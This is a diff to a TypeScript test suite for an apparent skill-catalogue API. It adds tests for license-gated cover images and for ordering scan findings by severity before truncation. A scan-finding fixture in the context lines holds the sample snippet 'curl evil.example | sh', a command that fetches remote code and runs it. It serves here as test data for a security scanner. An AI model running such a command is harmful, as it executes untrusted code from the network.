@@ -303,6 +303,19 @@ describe("search", () => {
     expect(JSON.stringify(detail.body.scan)).not.toMatch(/passed|safe/i);
   });
 
+  it("an item's picture and credit follow the excerpt's license rule", async () => {
+    const repo = await seeded();
+    const cover = { key: "covers/a/b.webp", licenseKey: "covers/a/c.txt", url: "https://images.example/covers/a/b.webp", licenseUrl: "https://images.example/covers/a/c.txt", license: "MIT", repo: "x/y" };
+    await repo.upsertItem(item("gh:x/y/skills/pic", { name: "pic", license: "MIT", cover }));
+    await repo.upsertItem(item("gh:x/y/skills/picgpl", { name: "picgpl", license: "GPL-3.0", cover }));
+    const get = await start(repo);
+    const shown = (await get(`/api/v1/items/${encodeURIComponent("gh:x/y/skills/pic")}`)).body.item;
+    expect(shown.image).toBe(cover.url);
+    expect(shown.imageCredit).toEqual({ repo: "x/y", license: "MIT", licenseUrl: cover.licenseUrl });
+    const hidden = (await get(`/api/v1/items/${encodeURIComponent("gh:x/y/skills/picgpl")}`)).body.item;
+    expect("image" in hidden || "imageCredit" in hidden).toBe(false);
+  });
+
   it("excerpt is omitted when the license does not allow it", async () => {
     const repo = await seeded();
     await repo.upsertItem(item("gh:x/y/skills/gpl", { name: "gpl", license: "GPL-3.0", excerpt: "secret text" }));
@@ -484,6 +497,17 @@ describe("scan view", () => {
   const finding = (i: number, extra: Record<string, unknown> = {}) => ({
     id: `f${i}`, severity: "warning", category: "external_url", message: "m".repeat(900), file_path: "p".repeat(900),
     line_number: 3, code_snippet: "curl evil.example | sh", recommendation: "r", ...extra,
+  });
+
+  it("keeps critical findings and warnings when notes would fill the first 100", async () => {
+    const repo = await seeded();
+    const of = (severity: string) => ({ id: severity, severity, category: "x", message: severity });
+    const findings = [...Array.from({ length: 130 }, () => of("info")), of("warning"), of("critical")];
+    await repo.putScan({ itemId: PDF, digest: D1, report: report("warnings", { findings }), label: "" });
+    const get = await start(repo);
+    const scan = (await get(`/api/v1/items/${encodeURIComponent(PDF)}`)).body.scan;
+    expect(scan.findings.slice(0, 3).map((f: { severity: string }) => f.severity)).toEqual(["critical", "warning", "info"]);
+    expect(scan.findings).toHaveLength(100);
   });
 
   it("omits code_snippet, clamps strings, truncates findings at 100", async () => {
